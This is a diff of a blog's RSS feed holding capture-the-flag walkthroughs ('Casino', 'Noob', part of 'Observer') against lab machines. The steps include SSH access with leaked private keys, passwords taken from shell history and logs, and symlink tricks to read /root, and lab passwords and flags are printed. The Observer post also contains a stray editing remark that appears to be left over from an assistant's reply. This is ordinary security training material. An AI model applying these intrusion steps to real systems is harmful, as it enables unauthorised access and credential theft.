+</span></span></code></pre></div><p><img alt="George SSH Key" loading="lazy" src="/images/hsm/casino/ssh_key_george.png"></p>
+<p>The recovered key did not authenticate on port <strong>22</strong>, but it successfully logged into the SSH service listening on <strong>2222</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh -i id_rsa george@10.0.31.196 -p <span style="color:#ae81ff">2222</span>
+</span></span></code></pre></div><p><img alt="SSH George" loading="lazy" src="/images/hsm/casino/ssh_george.png"></p>
+<p>Initial access was successfully obtained as <strong>george</strong>.</p>
+<hr>
+<p>After obtaining a shell I performed local enumeration.</p>
+<h3 id="current-user">Current User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>george
+</span></span></code></pre></div><h3 id="sudo-permissions">Sudo Permissions</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>George had no useful sudo permissions.</p>
+<p><img alt="George Sudo" loading="lazy" src="/images/hsm/casino/sudo_george.png"></p>
+<p>The user&rsquo;s shell history was readable.</p>
+<p>Inspecting <code>.bash_history</code> revealed credentials belonging to <strong>david</strong>.</p>
+<p><img alt="George History" loading="lazy" src="/images/hsm/casino/george_hist.png"></p>
+<p>Switching users:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su david
+</span></span></code></pre></div><p><img alt="su david" loading="lazy" src="/images/hsm/casino/su_david.png"></p>
+<p>I also noticed references to MySQL commands inside the history, but the MySQL client was not installed on the container.</p>
+<p><img alt="No MySQL" loading="lazy" src="/images/hsm/casino/no_mysql.png"></p>
+<p>Checking sudo again showed no privileges.</p>
+<p><img alt="David Sudo" loading="lazy" src="/images/hsm/casino/sudo_david.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="reading-log-files">Reading Log Files</h3>
+<p>Although <strong>david</strong> had no sudo rights, he belonged to the <strong>adm</strong> group.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span></code></pre></div><p>Membership in this group allows reading various system log files.</p>
+<p><img alt="adm Group" loading="lazy" src="/images/hsm/casino/adm_group.png"></p>
+<p>While reviewing the logs, I found the root password stored inside <code>provisioning.log</code>.</p>
+<p><img alt="Root Password" loading="lazy" src="/images/hsm/casino/found_root_password.png"></p>
+<p>Using the recovered password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su root
+</span></span></code></pre></div><p><img alt="Root Shell" loading="lazy" src="/images/hsm/casino/su_root.png"></p>
+<hr>
+<h2 id="root">Root</h2>
+<p>After switching to the root account I verified my privileges.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span><span style="display:flex;"><span>whoami
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>uid=0(root) gid=0(root) groups=0(root)
+</span></span></code></pre></div><p>Navigating to <code>/root</code> revealed the final flag.</p>
+<p><img alt="Root Flag" loading="lazy" src="/images/hsm/casino/root_flag.png"></p>
+<p>The machine was successfully compromised.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>george : SSH Private Key
+</span></span><span style="display:flex;"><span>david  : DavidPass2026!#
+</span></span><span style="display:flex;"><span>root   : R3s0rt_Sup3r_S3cr3t_R00t_2026!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HSM{g30rg3_n33ds_b3tt3r_ssh_k3y_p3rms}
+</span></span></code></pre></div><h3 id="root-1">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HSM{r3s0rt_w1f1_c0mpete_syst3m_pwn3d!}
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Port Scan
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>JavaScript Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Source Map Disclosure (.map Exposure)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Information Disclosure (Hidden Room Verification API)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Broken Authentication / Insecure Guest Verification
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Server-Side Template Injection (SSTI)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Remote Code Execution (RCE)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (George&#39;s SSH Private Key)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>SSH Access (Port 2222)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Credential Exposure (.bash_history)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Lateral Movement (george → david)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Insecure Group Membership (adm)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (Root Password in provisioning.log)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Privilege Escalation (su root)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Root
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection">PayloadsAllTheThings – Server-Side Template Injection</a></li>
+<li><a href="https://portswigger.net/web-security/server-side-template-injection">PortSwigger – Server-Side Template Injection</a></li>
+<li><a href="https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html">HackTricks – Server-Side Template Injection</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Noob - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/noob/</link>
       <pubDate>Fri, 24 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/noob/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.37&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by recovering an exposed SSH private key from the web server, and escalate privileges by abusing the web server&amp;rsquo;s ability to access files through symbolic links.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/noob/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.37 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp    open  ssh     OpenSSH 7.9p1 Debian 10+deb10u2
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;65530/tcp open  http    Golang net/http server
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Noob machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.37</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by recovering an exposed SSH private key from the web server, and escalate privileges by abusing the web server&rsquo;s ability to access files through symbolic links.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/noob/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.37 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp    open  ssh     OpenSSH 7.9p1 Debian 10+deb10u2
+</span></span><span style="display:flex;"><span>65530/tcp open  http    Golang net/http server
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li>SSH on port <strong>22</strong></li>
+<li>A Golang HTTP server on port <strong>65530</strong></li>
+</ul>
+<p>With a very small attack surface, the web service became the primary focus.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http">HTTP</h3>
+<p>Browsing to the web service returned only a simple <strong>404</strong> page with no additional information.</p>
+<p><img alt="HTTP" loading="lazy" src="/images/hmv/noob/http.png"></p>
+<p>I also checked for a <code>robots.txt</code> file, but none existed.</p>
+<p><img alt="Robots" loading="lazy" src="/images/hmv/noob/robots.png"></p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>Since the default page was unhelpful, I performed directory brute forcing.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -u http://10.10.10.37:65530/FUZZ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>     -w /usr/share/seclists/Discovery/Web-Content/common.txt
+</span></span></code></pre></div><p>The scan revealed an <code>index</code> page.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/index
+</span></span></code></pre></div><p><img alt="Found index" loading="lazy" src="/images/hmv/noob/found_index.png"></p>
+<p>Opening the page displayed only a short message.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Hi, You are close!
+</span></span></code></pre></div><p><img alt="Index page" loading="lazy" src="/images/hmv/noob/index.png"></p>
+<p>Continuing the enumeration revealed another interesting directory.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/nt4share
+</span></span></code></pre></div><p><img alt="NT4Share" loading="lazy" src="/images/hmv/noob/n4share.png"></p>
+<hr>
+<h3 id="exposed-ssh-key">Exposed SSH Key</h3>
+<p>Inside <code>/nt4share</code>, I found an SSH private key (<code>id_rsa</code>).</p>
+<p><img alt="SSH key" loading="lazy" src="/images/hmv/noob/ssh_key_web.png"></p>
+<p>The corresponding public key was also available.</p>
+<p><img alt="Public key" loading="lazy" src="/images/hmv/noob/pub_ssh_web.png"></p>
+<p>Inspecting the public key revealed the username:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>adela
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered private key, I authenticated through SSH.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">600</span> id_rsa
+</span></span><span style="display:flex;"><span>ssh -i id_rsa adela@10.10.10.37
+</span></span></code></pre></div><p>The login was successful.</p>
+<p><img alt="SSH as adela" loading="lazy" src="/images/hmv/noob/ssh_adela.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="enumeration-1">Enumeration</h3>
+<p>The first step was checking for common privilege escalation vectors.</p>
+<p>I attempted to check sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>However, <code>sudo</code> was not installed.</p>
+<p>I also checked for <code>doas</code>, but it was unavailable.</p>
+<p><img alt="sudo / doas" loading="lazy" src="/images/hmv/noob/sudo_doas.png"></p>
+<p>Next, I searched for Linux capabilities.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getcap -r / 2&gt;/dev/null
+</span></span></code></pre></div><p>No interesting capabilities were found.</p>
+<p><img alt="Capabilities" loading="lazy" src="/images/hmv/noob/cap.png"></p>
+<p>Finally, I searched for SUID binaries.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -perm -4000 -type f 2&gt;/dev/null
+</span></span></code></pre></div><p>Nothing useful was present.</p>
+<p><img alt="SUID binaries" loading="lazy" src="/images/hmv/noob/suid.png"></p>
+<hr>
+<h3 id="reading-root-files-via-symlink">Reading Root Files via Symlink</h3>
+<p>Since the traditional privilege escalation vectors failed, I considered the behavior of the Golang web server.</p>
+<p>If the web service was running as <strong>root</strong>, it might follow symbolic links and expose files outside of its intended directory.</p>
+<p>I created a symbolic link pointing to <code>/root</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ln -s /root root
+</span></span></code></pre></div><p>Requesting the linked directory through the web server exposed the contents of <code>/root</code>.</p>
+<p>Among the files was the root user&rsquo;s SSH private key.</p>
+<p><img alt="Root SSH key" loading="lazy" src="/images/hmv/noob/root_ssh_key.png"></p>
+<p>After downloading the key, I authenticated directly as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">600</span> root_id_rsa
+</span></span><span style="display:flex;"><span>ssh -i root_id_rsa root@10.10.10.37
+</span></span></code></pre></div><p>The login succeeded, resulting in full system compromise.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/noob/ssh_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>adela:&lt;SSH private key&gt;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:&lt;SSH private key&gt;
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMVVCXUIUHFDSUIYREWDS432
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMVA97DSA8732HJGDSA78623
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Observer - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/observer/</link>
       <pubDate>Thu, 23 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/observer/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.36&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through the vulnerable HTTP file observer service, and escalate privileges through exposed credentials and sudo permissions.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/observer/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.36 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     syn-ack OpenSSH 9.2p1 Debian 2 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3333/tcp open  http    syn-ack Golang net/http server
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed two exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Observer machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.36</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through the vulnerable HTTP file observer service, and escalate privileges through exposed credentials and sudo permissions.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/observer/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.36 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     syn-ack OpenSSH 9.2p1 Debian 2 (protocol 2.0)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>3333/tcp open  http    syn-ack Golang net/http server
+</span></span></code></pre></div><p>The scan revealed two exposed services:</p>
+<ul>
+<li>SSH running on port <code>22</code></li>
+<li>A custom Golang HTTP server running on port <code>3333</code></li>
+</ul>
+<p>The web service looked unusual, so further enumeration was performed.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http-service">HTTP Service</h3>
+<p>Accessing the service on port <code>3333</code> returned:</p>
+<p><img alt="HTTP page" loading="lazy" src="/images/hmv/observer/http.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>OBSERVING FILE: /home/ NOT EXIST
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&lt;!-- OxKmRNwKDOUnXzmDikdJPukQLaxAHzHMV --&gt;
+</span></span></code></pre></div><p>The response suggested that the application was attempting to access files inside the filesystem.</p>
+<p>The server appeared to be observing arbitrary file paths, so I attempted to discover readable files.</p>
+<hr>
+<p>This section is already structured well. I would only make a few wording fixes to improve flow and avoid repeating the SSH discovery twice:</p>
+<h3 id="file-enumeration">File Enumeration</h3>
+<p>Since the application appeared to check file existence, I attempted to brute force common sensitive files such as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>.bashrc
+</span></span><span style="display:flex;"><span>.ssh/id_rsa
+</span></span><span style="display:flex;"><span>.bash_history
+</span></span></code></pre></div><p>Using a users wordlist from SecLists, I discovered a valid user:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>jan
+</span></span></code></pre></div><p><img alt="Found user jan" loading="lazy" src="/images/hmv/observer/found_jan.png"></p>
+<p>Further enumeration revealed that the user&rsquo;s SSH private key was accessible:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/home/jan/.ssh/id_rsa
+</span></span></code></pre></div><p><img alt="SSH key discovery" loading="lazy" src="/images/hmv/observer/jan_key.png"></p>
+<p>After recovering the private key, I used it to authenticate as <code>jan</code> through SSH.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered SSH key:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh -i id_rsa jan@10.10.10.36
+</span></span></code></pre></div><p>SSH access was successful.</p>
+<p><img alt="SSH login" loading="lazy" src="/images/hmv/observer/ssh_jan.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="jan--root">jan → root</h3>
+<p>The first step after gaining access was checking sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/observer/sudo_jan.png"></p>
+<p>The user was allowed to execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/systemctl -l status
+</span></span></code></pre></div><p>as any user without a password.</p>
+<p>Although <code>systemctl status</code> can sometimes be abused for privilege escalation through its pager functionality, I was unable to leverage it in this environment. Further enumeration was required to find another privilege escalation path.</p>
+<hr>
+<h3 id="manual-enumeration">Manual Enumeration</h3>
+<p>I continued with manual enumeration.</p>
+<p>Inside <code>/opt</code>, I found a file named:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/opt/observer
+</span></span></code></pre></div><p><img alt="Observer binary" loading="lazy" src="/images/hmv/observer/opt_observer.png"></p>
+<p>The file did not reveal anything immediately useful.</p>
+<hr>
+<h3 id="abusing-the-file-observer">Abusing the File Observer</h3>
+<p>Because the HTTP service appeared to read files relative to paths, I tested whether symbolic links could expose protected directories.</p>
+<p>Inside the home directory:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ln -sf /root root
+</span></span></code></pre></div><p>This created a symbolic link pointing to <code>/root</code>.</p>
+<p><img alt="Symlink root" loading="lazy" src="/images/hmv/observer/symlink_root.png"></p>
+<p>After creating the link, the file observer could access files inside the root directory.</p>
+<p>I attempted to retrieve:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/root/.ssh/id_rsa
+</span></span></code></pre></div><p>but the SSH key was not accessible.</p>
+<p>However, the root flag was readable.</p>
+<p><img alt="Root flag" loading="lazy" src="/images/hmv/observer/curl_flag.png"></p>
+<hr>
+<h3 id="recovering-root-credentials">Recovering Root Credentials</h3>
